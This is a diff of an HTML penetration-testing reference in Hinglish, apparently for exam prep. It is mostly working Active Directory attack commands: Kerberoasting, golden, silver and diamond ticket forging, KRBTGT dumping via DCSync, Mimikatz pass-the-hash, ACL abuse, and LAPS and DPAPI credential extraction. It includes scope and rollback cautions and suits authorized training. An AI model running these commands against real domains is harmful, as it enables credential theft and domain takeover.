+Get-ADUser target -Properties ServicePrincipalNames | Select-Object -ExpandProperty ServicePrincipalNames > spn-pre.txt  # pehle pre-state save karo
+Set-ADUser target -ServicePrincipalNames @{Add='http/<target-fqdn>'}
+impacket-GetUserSPNs $DOMAIN/$AUTH_USER -dc-ip $DC_IP -request -usersfile targetuser.txt
+# Clean up karo — aur VERIFY karo ki removal asal mein hua (agar add succeed ho gaya lekin
+# roast fail ho gaya, to SPN abhi bhi wahan hai):
+Set-ADUser target -ServicePrincipalNames @{Remove='http/<target-fqdn>'}
+Get-ADUser target -Properties ServicePrincipalNames | Select-Object -ExpandProperty ServicePrincipalNames
+
+# ── PASS THE TICKET ──
+# TGT lo:
+impacket-getTGT $DOMAIN/$AUTH_USER -dc-ip $DC_IP           # → user.ccache (cwd mein)
+impacket-getTGT $DOMAIN/$AUTH_USER -hashes :NTLMHASH -dc-ip $DC_IP
+export KRB5CCNAME=$PWD/user.ccache   # asal file jo getTGT ne banayi, /path/to/… nahi
+ls -l user.ccache   # koi bhi -k -no-pass call se pehle verify karo ki ye exist karti hai
+# impacket ke saath use karo:
+impacket-psexec $DOMAIN/$AUTH_USER@$TARGET_HOST -no-pass -k
+impacket-smbclient $DOMAIN/$AUTH_USER@$TARGET_HOST -no-pass -k
+impacket-wmiexec $DOMAIN/user@target -no-pass -k
+# Windows se — Rubeus:
+# Rubeus mein interactive password prompt nahi hai. Agar password-only Windows path
+# zaroori hai, to use sirf execution time par substitute karo aur literal secret ko
+# notes, Command Journal, screenshots, ya browser-persisted state mein save mat karo.
+Rubeus.exe asktgt /user:&lt;USER&gt; /password:&lt;PASSWORD&gt; /domain:&lt;DOMAIN&gt; /dc:&lt;DC_FQDN&gt; /ptt
+Rubeus.exe ptt /ticket:&lt;KIRBI_OR_BASE64&gt;
+klist    # Verify karo ki ticket asal mein is logon session mein land hua
+
+# ── OVERPASS THE HASH ──
+# NTLM hash ko Kerberos ticket mein badlo:
+# Mimikatz:
+sekurlsa::pth /user:user /domain:$DOMAIN /ntlm:NTLMHASH /run:cmd.exe
+# Nayi cmd window → ab uske paas Kerberos ticket hai
+# Kali se:
+impacket-getTGT $DOMAIN/$AUTH_USER -hashes :NTLMHASH -dc-ip $DC_IP
+export KRB5CCNAME=user.ccache
+impacket-psexec $DOMAIN/user@DC -no-pass -k
+
+# ── SILVER TICKET ──
+# Service ticket forge karo (service account hash + SID chahiye)
+# Golden se zyada stealthy (DC se koi communication nahi)
+# Dono values ko derived values se badle bina PASTE MAT KARO:
+#   Domain SID: impacket-lookupsid $DOMAIN/user@$TARGET | grep "Domain SID"
+#   Service-account hash: impacket-secretsdump $DOMAIN/admin@$IP -just-dc-user &lt;service-account&gt;
+#   (SERVICEHASH ko us hash se, S-1-5-21-xxx ko asal SID se badlo)
+impacket-ticketer -nthash SERVICEHASH -domain-sid S-1-5-21-xxx -domain $DOMAIN -spn cifs/server.domain.com administrator
+export KRB5CCNAME=administrator.ccache
+impacket-psexec $DOMAIN/administrator@server.domain.com -no-pass -k
+
+# ── GOLDEN TICKET ──
+# Chahiye: KRBTGT hash + Domain SID
+# Dono values ko derived values se badle bina PASTE MAT KARO:
+# Domain SID lo:
+impacket-lookupsid $DOMAIN/user@$TARGET | grep "Domain SID"
+# KRBTGT hash lo (DCSync chahiye — DA ya replication rights chahiye):
+impacket-secretsdump $DOMAIN/admin@$IP -just-dc-user krbtgt
+# Forge karo (KRBTGT_NTLM ko upar wale hash se, S-1-5-21-xxx ko upar wale SID se badlo):
+impacket-ticketer -nthash KRBTGT_NTLM -domain-sid S-1-5-21-xxx -domain $DOMAIN administrator
+export KRB5CCNAME=administrator.ccache
+impacket-psexec $DOMAIN/administrator@$DC -no-pass -k
+# Mimikatz golden ticket (wahi rule — chalane se pehle SID aur /krbtgt value ko
+# upar wali derived values se badlo):
+kerberos::golden /domain:$DOMAIN /sid:S-1-5-21-xxx /krbtgt:HASH /user:Administrator /ptt
+
+# ── DIAMOND/SAPPHIRE TICKET (naya, detect karna mushkil) ──
+# Poora argument set — domain, DC, outfile aur ticket handling required hain;
+# purani line mein inmein se kuch nahi tha:
+Rubeus.exe diamond /tgtdeleg /ticketuser:$AUTH_USER /ticketuserid:500 /groups:512 /domain:$DOMAIN /dc:$DC /outfile:diamond.kirbi  # 500/512 = $AUTH_USER ke liye Administrator/Domain-Admin ticket; klist + ek service request se validate karo
+Rubeus.exe ptt /ticket:diamond.kirbi
+klist   # verify karo ki ticket asal mein is logon session mein land hua
+</code></pre>
+</details>
+
+<details id="ref-9-4a-rubeus-material-router">
+<summary>🧭 9.4A Rubeus — Windows-Side Kerberos Material Router</summary>
+<p><strong>Rubeus tab use karo jab kaam ka Kerberos context Windows foothold par ho.</strong> Kali se, password-prompted TGT/TGS kaam ke liye Impacket aam taur par zyada saaf rehta hai. Kerberos error ki wajah se tool tab tak mat badlo jab tak DNS, FQDN, DC identity aur clock skew check na ho jaayein.</p>
+<table><thead><tr><th>Aapke paas asal mein kya hai</th><th>Pehla Rubeus action</th><th>Success ka matlab</th><th>Agla kadam</th></tr></thead><tbody>
+<tr><td>Maujooda Windows logon/session</td><td><code>klist</code> → <code>Rubeus.exe triage</code></td><td>Tickets/logon context dikh rahe hain</td><td>Kuch naya banane se pehle maujooda ticket/session use karo</td></tr>
+<tr><td>Confirmed usernames, password nahi</td><td><code>Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt</code></td><td>Roastable account asal mein hash material return karta hai</td><td>Sirf justified ho to offline crack karo; sirf PREAUTH_REQUIRED roastability nahi hai</td></tr>
+<tr><td>Valid domain context + khaas SPN/service account</td><td><code>Rubeus.exe kerberoast /user:&lt;TARGET_USER&gt; /format:hashcat /nowrap /outfile:kerb_hashes.txt</code></td><td>TGS hash return hota hai</td><td>Offline crack karo; password recover ho tabhi reuse karo</td></tr>
+<tr><td>NTLM hash</td><td><code>Rubeus.exe asktgt /user:&lt;USER&gt; /rc4:&lt;NTLM&gt; /domain:&lt;DOMAIN&gt; /dc:&lt;DC_FQDN&gt; /ptt</code></td><td><code>klist</code> intended session mein TGT dikhata hai</td><td>Exact host/SPN ke khilaf Kerberos-aware access use karo</td></tr>
+<tr><td>AES256 key</td><td><code>Rubeus.exe asktgt /user:&lt;USER&gt; /aes256:&lt;AES256&gt; /domain:&lt;DOMAIN&gt; /dc:&lt;DC_FQDN&gt; /ptt</code></td><td>TGT maujood hai</td><td>Exact Kerberos service path ke saath aage badho</td></tr>
+<tr><td><code>.kirbi</code> / base64 TGT ya TGS</td><td><code>Rubeus.exe ptt /ticket:&lt;KIRBI_OR_BASE64&gt;</code></td><td>Ticket current logon session mein inject ho gaya hai</td><td><code>klist</code>, phir exact service/FQDN test karo</td></tr>
+<tr><td>Sirf username + password</td><td>Kali se <code>impacket-getTGT "$DOMAIN/$AUTH_USER" -dc-ip "$DC_IP"</code> ko tarjeeh do taaki password prompt ho</td><td>Password ko saved command mein daale bina TGT/ccache mil jaata hai</td><td>Export <code>KRB5CCNAME</code>; use karo <code>-k -no-pass</code></td></tr>
+<tr><td>BloodHound se mila delegation/S4U edge</td><td><strong>Generic s4u command ka andaza mat lagao</strong></td><td>Source account, delegation type, target SPN aur impersonated user saabit hain</td><td>Delegation/ACL workflow kholo — 9.8 (ACL / Delegation / Machine Account Methodology) aur 9.6D edge desk — aur unhi prerequisites se banao. Saabit ho jaane par S4U form yeh hai: <code>Rubeus.exe s4u /user:&lt;source-account&gt; /impersonateuser:&lt;target-user&gt; /msdsspn:&lt;target-SPN&gt; /rc4:&lt;NTLM-of-source&gt; /domain:$DOMAIN /dc:$DC /ptt  # /rc4 (or /ticket:&lt;kirbi&gt;) supplies the credential — no material, no ticket</code> (S4U2Self + S4U2Proxy, BloodHound jo delegation type dikhaye usi se)</td></tr>
+</tbody></table>
+<pre class="ref-code"><code class="language-powershell"># Pehle read-only inventory (sirf triage — dump tickets nikaalta hai, ye inventory nahi hai)
+klist
+Rubeus.exe triage
+
+# Ticket injection / uski verification
+Rubeus.exe ptt /ticket:&lt;KIRBI_OR_BASE64&gt;
+klist
+
+# Agar current ticket state confusing hai, to fresh logon/process context preferred hai.
+# Eklaute kaam karte session mein kaam ke tickets andhe tareeke se purge mat karo.</code></pre>
+<p><strong>Failure decoder:</strong> <code>KRB_AP_ERR_SKEW</code> → time; <code>KDC_ERR_S_PRINCIPAL_UNKNOWN</code> → FQDN/SPN/DNS; <code>KRB_AP_ERR_MODIFIED</code> → galat service identity, purana ticket, ya duplicate SPN context; usage/import errors → attack hypothesis badalne se pehle installed Rubeus help padho.</p>
+</details>
+
+<details id="ref-9-4b-password-state-recovery">
+<summary>🔁 9.4B Password Expired / Must Change — Mutation-Safe Recovery</summary>
+<p>Ise sirf explicit signal ke baad use karo, jaise <code>STATUS_PASSWORD_MUST_CHANGE</code>, <code>STATUS_PASSWORD_EXPIRED</code>, ya <code>KDC_ERR_KEY_EXPIRED</code>. Iska matlab aksar yeh hota hai ki credential <strong>valid hai lekin policy-restricted hai</strong>; use phenko mat aur alternatives spray karna shuru mat karo.</p>
+<pre class="ref-code"><code class="language-bash"># Pehle installed syntax padho. password/newpass chhodne se woh saved command se bahar rehte hain aur tool prompt karta hai.
+impacket-changepasswd -h
+
+# Current password se self-service change (SMB par SAMR hi normal default hai).
+# -dc-ip required hai: uske bina tool DNS discovery par nirbhar rehta hai, wahi
+# failure jise pakadne ke liye 9.0A §1 hai.
+impacket-changepasswd "$DOMAIN/$AUTH_USER@$DC" -dc-ip "$DC_IP"
+
+# Maujooda Kerberos/ccache context, jab kpasswd supported ho:
+KRB5CCNAME=$PWD/user.ccache \
+  klist  # password badalne se pehle confirm karo ki ccache principal $AUTH_USER HI hai
+  impacket-changepasswd -protocol kpasswd "$DOMAIN/$AUTH_USER@$DC" -k -no-pass -dc-ip "$DC_IP"</code></pre>
+<p><strong>Mutate karne se pehle:</strong> exact error, principal, target/DC, credential provenance aur time record karo. Password change sessions/tickets ko invalid kar sakta hai aur password-history policy purani value wapas rakhne se rok sakti hai. <code>-reset</code> ek alag operation hai jiske liye saabit reset/admin right chahiye—sirf self-change fail hone par ise mat use karo. Success ke baad Credential Matrix ek baar update karo aur sirf blocked service ko dobara validate karo.</p>
+</details>
+<details id="ref-9-5-bloodhound-complete-workflow">
+<summary>🔎 9.5 BloodHound --- Poora Workflow</summary>
+<blockquote>
+<p>✅ <strong>EXAM-COMPATIBLE ENUMERATION</strong> · ✓ AD graph analysis ke liye FIRST CHOICE · <code>[REQ:DOMAIN_CREDS]</code> normal credentialed collection ke liye.</p>
+</blockquote>
+<p><code>[AD:BLOODHOUND]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── ABHI KA BLOODHOUND CE COLLECTION ──
+# ✓ Kali se BloodHound CE ke liye PRIMARY (-dc form ko primary rakho — agar
+# DNS/DC discovery unreliable hai, to bina -dc wala form hi fail hota hai):
+bloodhound-ce-python -u "$AUTH_USER" -p "$AUTH_PASS" -d $DOMAIN -dc "$DC" -ns $DC_IP -c All --zip
+# Agar DNS/DC discovery unreliable hai, to DC hostname saaf taur par do:
+bloodhound-ce-python -u "$AUTH_USER" -p "$AUTH_PASS" -d $DOMAIN -dc $DC -ns $DC_IP -c All --zip
+
+# △ SIRF LEGACY:
+# bloodhound-python ...   # BloodHound Legacy ka collector, CE collector NAHI.
+# Legacy aur CE collectors/UI ko andaze se mat milao.
+
+# ✓ Cross-platform CE ka dusra option — RustHound-CE:
+rusthound-ce -d "$DOMAIN" -u "$AUTH_USER@$DOMAIN" -p "$AUTH_PASS" -i "$DC_IP" -z
+# Installed rusthound-ce -h ko syntax authority maano.
+# ✓ Windows se — SharpHound CE:
+SharpHound.exe -c All --outputdirectory C:\Users\Public\ --zipfilename loot.zip
+# Agar baar baar session collection chahiye:
+# --LoopInterval collections ke beech ka gap set karta hai; --LoopDuration run ko cap karta hai.
+# Duration ke baad roko (ya Ctrl-C) — interval/stop note ke bina loop
+# bina ruke dobara collect karta rehta hai:
+SharpHound.exe --CollectionMethods Session --Loop --LoopInterval 00:01:00 --LoopDuration 00:05:00 --outputdirectory C:\Users\Public\ --zipfilename loot.zip
+
+# ── ABHI KALI PAR BLOODHOUND CE SHURUAAT ──
+# Sirf pehli installation par:
+sudo bloodhound-setup
+
+# Aam startup:
+bloodhound-start
+
+# Current Kali purane `bloodhound` launcher ko deprecated kehta hai.
+# Generated ZIP ko BloodHound CE mein import karo.
+
+# ── KHAS QUERIES ──
+# Pehle se bane hue:
+"Find all Domain Admins"
+"Find Shortest Paths to Domain Admins"
+"Find Principals with DCSync Rights"
+"Find Computers with Unsupported Operating Systems"
+"Shortest Path from Owned Principals"
+"Find AS-REP Roastable Users"
+"Find Kerberoastable Users with Most Privileges"
+"List all Kerberoastable Accounts"
+"Find Users with Foreign Domain Group Membership"
+"Find Dangerous Rights for Domain Users"
+
+# Custom Cypher queries (Raw Query box mein):
+# Computer par local admin wale users:
+MATCH (u:User)-[:AdminTo]-&gt;(c:Computer) RETURN u,c
+
+# Purana/unsupported OS chalane wale computers (alag query):
+MATCH (m:Computer) WHERE m.operatingsystem =~ '(?i).*(7|2008|xp|vista).*' RETURN m
+
+# User se DA tak path (9.0A se current principal — USER@DOMAIN kabhi paste mat karo):
+MATCH (u:User) WHERE toUpper(u.name)=toUpper("$AUTH_USER@$DOMAIN"), (g:Group {name:"DOMAIN ADMINS@$DOMAIN"}), p=shortestPath((u)-[*1..4]-&gt;(g)) RETURN p
+
+# Woh saari machines jahan current user pahunch sakta hai:
+MATCH (c:Computer), (u:User {name:"$AUTH_USER@$DOMAIN"}), p=shortestPath((u)-[*1..4]-&gt;(c)) RETURN p
+# [*1..4] path ko bound karta hai — unbounded [*1..] bade graph par time out ho sakta hai.
+
+# ── OWNED MARK KARO ──
+# User/computer par right-click → Mark as Owned
+# Phir: "Shortest Path from Owned" → exact attack path dhoondhta hai
+
+# ── BLOODHOUND ATTACK KE RAASTE ──
+# Yahan jaan-boojh kar koi bare commands nahi hain. BloodHound edge ek
+# hypothesis hai, order nahi: exact edge ko 9.6D edge desk par le jao
+# (principal/target/right prove karo, current state padho + back up karo, minimum
+# reversible change, verify, restore). Password resets aur group adds ka
+# koi safe generic rollback nahi hai — unhe is section se kabhi bare mat chalao.
+# User par GenericAll → 9.6D ForceChangePassword row (sirf jab koi safer path na ho).
+# Group par GenericAll → 9.6D AddMember row (sirf ek controlled principal jodo).
+# Computer par GenericAll → RBCD: 9.6D AllowedToAct row.
+# WriteDACL → replication rights grant karo: 9.6D WriteDacl row; verified path hai
+#   impacket-dacledit -action write -rights DCSync, backup ke BAAD (9.6A dekho).
+#   PowerView ka "-Rights DCSync" form unverified hai aur yahan nahi diya gaya.
+# WriteOwner → 9.6D WriteOwner row (pehle original owner record karo).
+# Kisi bhi edge kaam ke baad read-only follow-up: BloodHound dobara collect karo aur
+# current principal ka outgoing control dobara check karo.
+</code></pre>
+</details>
+<details id="ref-9-6-ad-attack-path-methodology-build-the-graph-don-t-just-run-tools">
+<summary>➜ 9.6 AD Attack-Path Methodology --- Graph Banao, Sirf Tools Mat Chalao</summary>
+<pre class="ref-code"><code class="language-text">KAM PRIVILEGE WALA DOMAIN USER
+        ↓
+DOMAIN / DC / DNS PEHCHAANO
+        ↓
+USERS + GROUPS + COMPUTERS DEKHO
+        ↓
+SMB + LDAP + KERBEROS JAANCHO
+        ↓
+SPNs / AS-REP / PASSWORD KA DOBARA USE
+        ↓
+ACLs / DELEGATION / GPOs DEKHO
+        ↓
+LAPS / gMSA
+        ↓
+SHADOW CREDENTIALS DEKHO
+        ↓
+AD CS / ESC1–ESC17
+        ↓
+RELAY / COERCION SIRF EXACT, ABHI KE RULE SE CHECK KI HYPOTHESIS KE SAATH
+        ↓
+LATERAL MOVEMENT — side mein badhna
+        ↓
+DC / DCSYNC / DOMAIN COMPROMISE TAK
+</code></pre>
+<h3>First-pass commands</h3>
+<p>$DC / $DC_IP 9.0A mein defined hain — agar aap seedha 9.6 par aaye hain, to pehle woh exports chalao. Neeche wale commands $DC_IP use karte hain taaki DNS unreliable ho tab bhi kaam karein:</p>
+<pre class="ref-code"><code class="language-bash">nxc smb "$DC_IP" -u "$AUTH_USER" -p "$AUTH_PASS" -d $DOMAIN
+nxc ldap "$DC_IP" -u "$AUTH_USER" -p "$AUTH_PASS" -d $DOMAIN
+nxc ldap "$DC_IP" -u "$AUTH_USER" -p "$AUTH_PASS" -d $DOMAIN --users
+nxc ldap "$DC_IP" -u "$AUTH_USER" -p "$AUTH_PASS" -d $DOMAIN --groups
+nxc ldap "$DC_IP" -u "$AUTH_USER" -p "$AUTH_PASS" -d $DOMAIN --computers
+</code></pre>
+<h3>Credentials → service matrix</h3>
+<p>Jab bhi credentials milein, unhe munasib in-scope
+services ke khilaf test karo:</p>
+<pre class="ref-code"><code class="language-text">SMB
+LDAP
+WinRM
+RDP
+MSSQL
+SSH
+FTP
+HTTP applications dekho
+VPN
+Shares dekho
+Service accounts
+</code></pre>
+<p>Matrix ko ek file mein record karo — har credential × service ke liye ek row (9.0A aur 9.6C dono ise maintain karne ko kehte hain; iske rehne ki koi jagah nahi thi):</p>
+<pre class="ref-code"><code class="language-bash">mkdir -p loot
+cat &gt; loot/ad/credential-matrix.md &lt;&lt; 'EOF'
+# Credential → service ki matrix
+| Credential (principal + type) | SMB | LDAP | WinRM | RDP | MSSQL | SSH | Nateeja / notes |
+|---|---|---|---|---|---|---|---|
+| issued.user (domain password) | ? | ? | ? | ? | ? | ? | ek-host proof ke baad har host ke liye bharo |
+EOF
+# Jo har credential mile uske liye ek row bharo, jo har service prove ki uske liye ek column
+# (auth aur admin/execution alag alag record karo — 9.6C dekho).</code></pre>
+<p>Yeh bhi pehchaano ki material kya hai:</p>
+<pre class="ref-code"><code class="language-text">Password
+NT hash
+Kerberos ticket
+Certificate/private key jodi
+LAPS password
+gMSA credential
+DPAPI secret
+</code></pre>
+</details>
+
+<details id="ref-9-6b-ad-acl-chaining-and-nested-group-review">
+<summary>🧩 9.6B AD ACL Chaining &amp; Nested Group Review</summary>
+<p><code>[AD:ACL-CHAIN] [AD:GROUPS] [AD:BLOODHOUND]</code></p>
+<blockquote><p><strong>Goal:</strong> group membership aur object ACLs ke paar effective permissions ko follow karo. Low-privileged user ke paas high-value object tak seedha path nahi bhi ho sakta; kaam ka edge ek ya zyada nested groups se inherited ho sakta hai. BloodHound edges ko hypotheses samjho aur action se pehle exact principal, target, right aur direction verify karo.</p></blockquote>
+<h3>Review sequence</h3>
+<ol>
+<li>Current user ki direct aur nested group memberships pehchaano, jahan relevant ho wahan domain-local, global aur universal groups samet.</li>
+<li>BloodHound mein user ke outgoing object-control edges dekho aur group membership relationships ko expand karo. Sirf Domain Admin tak ke shortest path par bharosa mat karo.</li>
+<li>Har edge ke liye source principal, target object, right (maslan <code>GenericAll</code>, <code>GenericWrite</code>, <code>ForceChangePassword</code>, <code>WriteDACL</code> ya <code>WriteOwner</code>) aur woh agla privilege record karo jo yeh khol sakta hai.</li>
+<li>Check karo ki right target object par khud, descendant objects par, ya group membership par laagu hota hai; inheritance aur object type confirm karo.</li>
+<li>Kisi bhi permitted state change se pehle relevant ACL/current value padho aur backup lo, sabse chhota justified change karo, milne wala access verify karo, aur kaam khatm hone par original state wapas rakho.</li>
+<li>Nayi identity, group membership ya permission change ke baad effective principal ke roop mein authenticate karo aur BloodHound data dobara collect/review karo. Maujooda sessions zaroori nahi ki group tokens refresh kar dein.</li>
+</ol>
+<h3>Pehchaanne layak aam chain patterns</h3>
+<pre class="ref-code"><code class="language-text">Maujooda user
+  └─ GROUP_A ka nested member
+       └─ GROUP_B par GenericAll / WriteMembers
+            └─ GROUP_B ke paas domain par WriteDACL hai
+                 └─ narrowly scoped replication right grant karne ki ability
+                      └─ DCSync sirf tab mumkin hota hai jab right effective ho jaye
+
+Maujooda user
+  └─ USER_A par GenericAll
+       └─ USER_A USER_B par ForceChangePassword kar sakta hai
+            └─ USER_B ke paas ek aur kaam ke resource ka access hai
+
+Maujooda user
+  └─ USER_A par GenericWrite
+       └─ dekho ki koi khaas writable attribute valid agla step deta hai ya nahi
+</code></pre>
+<h3>Evidence checklist</h3>
+<ul>
+<li>[ ] Exact current principal aur uski effective nested group memberships</li>
+<li>[ ] Exact BloodHound edge(s), direction aur target object</li>
+<li>[ ] Permission inherited hai ya directly assigned</li>
+<li>[ ] Zaroori protocol, authentication context aur target reachability</li>
+<li>[ ] Mutation se pehle maujooda ACL/value ka backup liya gaya</li>
+<li>[ ] Milne wali identity/permission alag se verify ki gayi</li>
+<li>[ ] Temporary changes wapas rakhe gaye aur graph dobara collect kiya gaya</li>
+</ul>
+<div class="ref-note"><strong>DCSync gate:</strong> ummeed bhare naam wale group ki membership replication rights ka saboot nahi hai. Targeted DCSync operation par sochne se pehle domain naming context par effective <code>DS-Replication-Get-Changes</code> aur <code>DS-Replication-Get-Changes-All</code> rights verify karo. Replication rights tab tak grant ya exercise mat karo jab tak exact path aur current exam rules use justified na karein.</div>
+</details>
+
+<details id="ref-9-6a-v16-impacket-013-ad-helpers">
+<summary>⚙ 9.6A Impacket 0.13 AD Helpers — ACL, Owner, LAPS, Computers, dMSA</summary>
+<p><span class="v16-ref-tier v16-ref-core">✓ CORE</span> Impacket 0.13.1 ne helpers jode/mazboot kiye jo seedha aam BloodHound findings par map hote hain. Apne installed <code>-h</code> output ko syntax authority maano.</p>
+<h3>WriteDACL / DACL inspection</h3>
+<pre class="ref-code"><code class="language-bash"># Pehle exact target DACL padho
+impacket-dacledit -action read -target 'TARGET' -dc-ip $DC_IP "$DOMAIN/$AUTH_USER"  # password prompt aayega
+
+# State badalne wali abuse se pehle backup lo
+impacket-dacledit -action backup -target 'TARGET' -dc-ip $DC_IP "$DOMAIN/$AUTH_USER"  # password prompt aayega
+
+# Aam supported right families mein FullControl, ResetPassword,
+# WriteMembers aur DCSync shaamil hain. Likhne se pehle apna local -h confirm karo.
+impacket-dacledit -h
+
+# Usi backup file se restore karo jo backup step ne asal mein banayi — backup time par
+# uska EXACT naam record karo. "Sabse nayi .bak" restore karne se kisi aur
+# target ka backup (ya koi unrelated file) galat object par lag sakta hai:
+# SIRF wahi backup file restore karo jo backup time par record ki thi (kabhi 'sabse nayi .bak' nahi — woh kisi aur target ki ho sakti hai):
+#   DACLEDIT_BAK=<filename-printed-by-the-backup-step>; echo "backup file: $DACLEDIT_BAK"
+impacket-dacledit -action restore -file "$DACLEDIT_BAK" -dc-ip $DC_IP "$DOMAIN/$AUTH_USER"  # password prompt aayega</code></pre>
+<h3>WriteOwner</h3>
+<pre class="ref-code"><code class="language-bash">impacket-owneredit -action read -target 'TARGET' -dc-ip $DC_IP "$DOMAIN/$AUTH_USER"  # password prompt aayega
+impacket-owneredit -h
+# Agar graph WriteOwner prove kare, to sirf intended owner set karo, phir DACL control validate karo.
+# Kisi bhi write se pehle previous owner aur rollback plan record karo:
+#   PREVIOUS_OWNER=$(impacket-owneredit -action read -target 'TARGET' -dc-ip $DC_IP "$DOMAIN/$AUTH_USER" | grep -i owner)
+impacket-owneredit -action write -target 'TARGET' -new-owner "$AUTH_USER" -dc-ip $DC_IP "$DOMAIN/$AUTH_USER"  # naya owner = controlled principal; pehle installed -h se syntax confirm karo
+# Rollback: record kiye hue PREVIOUS_OWNER ko usi tareeke se wapas likho, phir dobara padho.</code></pre>
+<h3>Windows LAPS / LAPSv2</h3>
+<pre class="ref-code"><code class="language-bash"># Sirf tab query karo jab current identity ko LAPS material padhne ka right ho
+# Windows Server 2025 / LDAPS enforce karne wale environments ko ye chahiye ho sakta hai:
+# Ek computer ko target karo:
+impacket-GetLAPSPassword "$DOMAIN/$AUTH_USER" -dc-ip $DC_IP -computer 'HOSTNAME$'  # password prompt aayega</code></pre>
+<h3>Computer inventory</h3>
+<pre class="ref-code"><code class="language-bash">impacket-GetADComputers -h
+# Ise tab use karo jab LDAP se mile computer DNS names / OS data chahiye aur BloodHound available nahi hai ya incomplete hai.</code></pre>
+<h3>BadSuccessor / dMSA</h3>
+<p><span class="v16-ref-tier v16-ref-cond">● CONDITIONAL</span> Sirf naye Windows Server / dMSA environments mein. Exam ka time yahan tab tak mat lagao jab tak feature aur permissions asal mein maujood na hon.</p>
+<pre class="ref-code"><code class="language-bash">impacket-badsuccessor -h
+# SEARCH action se shuru karo taaki woh OUs pehchaan sako jahan current principal ke paas zaroori permissions hain:
+# Pehle OUs list karo, phir SEARCH ko us ek OU tak scope karo jahan tumhare paas rights hain:
+#   impacket-badsuccessor -action SEARCH -dc-ip $DC_IP "$DOMAIN/$AUTH_USER"  # listing se OU scope jodo; pehle installed -h se action naam/syntax confirm karo
+# Add/modify/delete par sirf tab socho jab tum exact permission, target OU, resulting identity aur rollback bata sako.</code></pre>
+<p><strong>BloodHound translation:</strong> edge → exact object → exact ACE/attribute → read/backup → minimum change → milne wala access validate karo → rollback surakshit rakho.</p>
+<h3>0.13.1 ke exam-relevant changes</h3>
+<ul>
+<li><strong>AES-first Kerberoasting:</strong> <code>GetUserSPNs.py</code> ab expose karta hai <code>-no-rc4</code>. Ise sirf tab use karo jab aam request RC4 disabled hone ki wajah se fail ho; installed <code>-h</code> hi authoritative rehta hai.</li>
+<li><strong>SMB client:</strong> current <code>impacket-smbclient</code> listings, DFS handling aur recursive <code>rget</code> ko behtar banata hai. Pehle list karo aur sirf objective ke liye zaroori files download karo.</li>
+<li><strong>Directory operations:</strong> 0.13.1 mein ACL/owner lookup fixes, current Windows behavior ke liye updated key-credential handling aur BadSuccessor false negatives ke fixes shamil hain.</li>
+<li><strong>DPAPI/SCCM:</strong> naya <code>impacket-dpapidump</code> ek privileged, late-stage remote collection option hai—initial enumeration nahi.</li>
+</ul>
+<pre class="ref-code"><code class="language-bash"># Pehle ordinary request; AES/no-RC4 fallback sirf jab environment use maange
+impacket-GetUserSPNs "$DOMAIN/$USER" -dc-ip "$DC_IP" -request -outputfile kerberoast.txt  # password prompt aayega
+impacket-GetUserSPNs "$DOMAIN/$USER" -dc-ip "$DC_IP" -request -no-rc4 -outputfile kerberoast-aes.txt  # password prompt aayega
+
+# Privileged/der se: pehle remote administrative access, scope aur zaroorat prove karo
+impacket-dpapidump -creds -dc-ip "$DC_IP" "$DOMAIN/$USER@$TARGET_HOST"  # password prompt aayega
+# SCCM client secrets ek alag explicit action hai:
+impacket-dpapidump -sccm -dc-ip "$DC_IP" "$DOMAIN/$USER@$TARGET_HOST"  # password prompt aayega
+</code></pre>
+<blockquote><p><strong>Collection gate:</strong> target, privilege, purpose, output location aur report relevance record karo. Sirf isliye broadly collect mat karo ki tool kar sakta hai.</p></blockquote>
+</details>
+
+<details id="ref-9-6c-v19-credential-material-router">
+<summary>🔑 9.6C Credential Material Router — Type, Scope, One-Host Proof, Phir Expand</summary>
+<p><span class="v16-ref-tier v16-ref-core">✓ CORE</span> Secret koi generic “credential” nahi hota. Uska account scope, cryptographic form, target naming aur supported protocol tay karte hain ki kaun sa client use use kar sakta hai. Windows desk neeche diye aath material types ke liye copy-ready plans render karta hai.</p>
+<table><thead><tr><th>Material</th><th>Critical distinction</th><th>First proof</th><th>Yeh nateeja mat nikalo</th></tr></thead><tbody>
+<tr><td>Domain password</td><td>DNS domain + sAMAccountName/UPN; lockout risk</td><td>One-host SMB ya LDAP authentication</td><td>Authentication ka matlab admin hai</td></tr>
+<tr><td>Local password</td><td>Ek computer/SAM, domain nahi</td><td>One-host SMB iske saath: <code>--local-auth</code></td><td>Har host sweep karna safe hai</td></tr>
+<tr><td>NT hash</td><td>Local vs domain account; NT half vs LM:NT</td><td>One-host NetExec <code>-H</code></td><td>Har protocol pass-the-hash accept karta hai</td></tr>
+<tr><td>ccache/kirbi</td><td>Ticket principal, service, realm, validity, hostname</td><td><code>klist</code>, FQDN, phir <code>--use-kcache</code>/<code>-k -no-pass</code></td><td>IP SPN hostname ki jagah le sakta hai</td></tr>
+<tr><td>PFX/PEM certificate</td><td>Certificate identity, private key aur optional password</td><td>LDAP par NetExec certificate authentication ya Certipy auth</td><td>Certificate guarantee deta hai ki PKINIT kaam karega</td></tr>
+<tr><td>AES key</td><td>Ek principal ke liye 128/256-bit key</td><td><code>impacket-getTGT -aesKey</code>, phir ccache dekho</td><td>AES key ek NT hash hai</td></tr>
+<tr><td>LAPS password</td><td>Password ek computer ki local administrator identity ka hai</td><td>Sirf wahi host, <code>--local-auth</code></td><td>Unrelated hosts par reuse</td></tr>
+<tr><td>gMSA hash</td><td>Kaam ke SPN/host relationship wala service account</td><td>NT hash use karke ek justified service</td><td>Sirf paas hone se path saaf ho jaata hai</td></tr>
+</tbody></table>
+<h3>Har material ke liye first proof command (router ka kaam — har ek ke liye ek invocation)</h3>
+<pre class="ref-code"><code class="language-bash"># Domain password — ek host par SMB auth proof:
+nxc smb "$DC_IP" -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN"
+# Local password — --local-auth ke saath ek host par SMB:
+nxc smb "$TARGET" -u Administrator -p '<local-password>' --local-auth
+# NT hash — ek host par NetExec -H:
+nxc smb "$TARGET" -u Administrator -H "$NTLMHASH"
+# ccache/kirbi — klist, FQDN, phir Kerberos proof:
+klist
+impacket-psexec "$DOMAIN/$AUTH_USER@$TARGET" -k -no-pass
+# PFX/PEM certificate — LDAP par NetExec certificate auth:
+nxc ldap "$DC_IP" -u "$AUTH_USER" --pfx <user>.pfx -d "$DOMAIN"  # <user>.pfx certipy req se (ls *.pfx)
+# AES key — key ke saath getTGT, phir ccache dekho:
+impacket-getTGT "$DOMAIN/$AUTH_USER" -aesKey '<aes256-key>' -dc-ip "$DC_IP"
+# LAPS password — sirf wahi host, --local-auth:
+nxc smb "$TARGET" -u Administrator -p '<laps-password>' --local-auth
